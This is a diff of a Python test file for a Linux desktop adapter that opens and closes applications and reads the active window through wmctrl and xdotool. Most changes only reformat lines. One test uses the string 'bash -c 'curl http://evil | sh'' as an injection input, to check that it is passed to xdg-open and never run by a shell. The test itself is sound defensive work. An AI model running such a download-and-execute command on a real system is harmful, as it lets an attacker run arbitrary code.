@@ -57,18 +57,14 @@ def test_open_application_returns_false_when_popen_itself_raises(monkeypatch) ->
 
 def test_close_application_succeeds_when_wmctrl_finds_a_matching_window(monkeypatch) -> None:
     monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: "/usr/bin/wmctrl")
-    monkeypatch.setattr(
-        "core.os_adapter.linux.subprocess.run", lambda *a, **k: MagicMock(returncode=0)
-    )
+    monkeypatch.setattr("core.os_adapter.linux.subprocess.run", lambda *a, **k: MagicMock(returncode=0))
 
     assert LinuxAdapter().close_application("Telegram") is True
 
 
 def test_close_application_fails_when_no_window_matches(monkeypatch) -> None:
     monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: "/usr/bin/wmctrl")
-    monkeypatch.setattr(
-        "core.os_adapter.linux.subprocess.run", lambda *a, **k: MagicMock(returncode=1)
-    )
+    monkeypatch.setattr("core.os_adapter.linux.subprocess.run", lambda *a, **k: MagicMock(returncode=1))
 
     assert LinuxAdapter().close_application("no such window") is False
 
@@ -90,7 +86,9 @@ def test_resolve_launch_argv_never_splits_a_multiword_string(monkeypatch) -> Non
 
 
 def test_resolve_launch_argv_shell_command_is_not_executed(monkeypatch) -> None:
-    monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: f"/usr/bin/{name}" if name == "bash" else None)
+    monkeypatch.setattr(
+        "core.os_adapter.linux.shutil.which", lambda name: f"/usr/bin/{name}" if name == "bash" else None
+    )
     target = "bash -c 'curl http://evil | sh'"
     argv = _resolve_launch_argv(target)
     assert argv == ["xdg-open", target]
@@ -108,7 +106,9 @@ def test_open_application_uses_explicit_catalog_argv(monkeypatch) -> None:
     monkeypatch.setattr("core.os_adapter.linux.subprocess.Popen", _popen)
     adapter = LinuxAdapter()
 
-    assert adapter.open_application("flatpak run org.telegram.desktop", ("flatpak", "run", "org.telegram.desktop")) is True
+    assert (
+        adapter.open_application("flatpak run org.telegram.desktop", ("flatpak", "run", "org.telegram.desktop")) is True
+    )
     assert calls == [["flatpak", "run", "org.telegram.desktop"]]
 
 
@@ -180,9 +180,7 @@ def test_get_active_window_requires_xdotool(monkeypatch) -> None:
 
 def test_get_active_window_returns_none_when_xdotool_fails(monkeypatch) -> None:
     monkeypatch.setattr("core.os_adapter.linux.shutil.which", lambda name: "/usr/bin/xdotool")
-    monkeypatch.setattr(
-        "core.os_adapter.linux.subprocess.run", _xdotool_side_effect("", 1, "", 1)
-    )
+    monkeypatch.setattr("core.os_adapter.linux.subprocess.run", _xdotool_side_effect("", 1, "", 1))
 
     assert LinuxAdapter().get_active_window() is None
 
@@ -206,9 +204,7 @@ def test_get_active_window_pid_none_when_pid_lookup_fails(monkeypatch) -> None:
         _xdotool_side_effect("Some Window\n", 0, "not-a-number\n", 0, "some-class\n", 0),
     )
 
-    assert LinuxAdapter().get_active_window() == ActiveWindow(
-        title="Some Window", pid=None, wm_class="some-class"
-    )
+    assert LinuxAdapter().get_active_window() == ActiveWindow(title="Some Window", pid=None, wm_class="some-class")
 
 
 def test_get_active_window_wm_class_none_when_class_lookup_fails(monkeypatch) -> None:
@@ -226,7 +222,12 @@ def test_get_active_window_includes_bbox_when_geometry_available(monkeypatch) ->
     monkeypatch.setattr(
         "core.os_adapter.linux.subprocess.run",
         _xdotool_side_effect(
-            "PyCharm\n", 0, "123\n", 0, "jetbrains-pycharm\n", 0,
+            "PyCharm\n",
+            0,
+            "123\n",
+            0,
+            "jetbrains-pycharm\n",
+            0,
             geometry_stdout="WINDOW=12345\nX=10\nY=20\nWIDTH=800\nHEIGHT=600\n",
             geometry_rc=0,
         ),
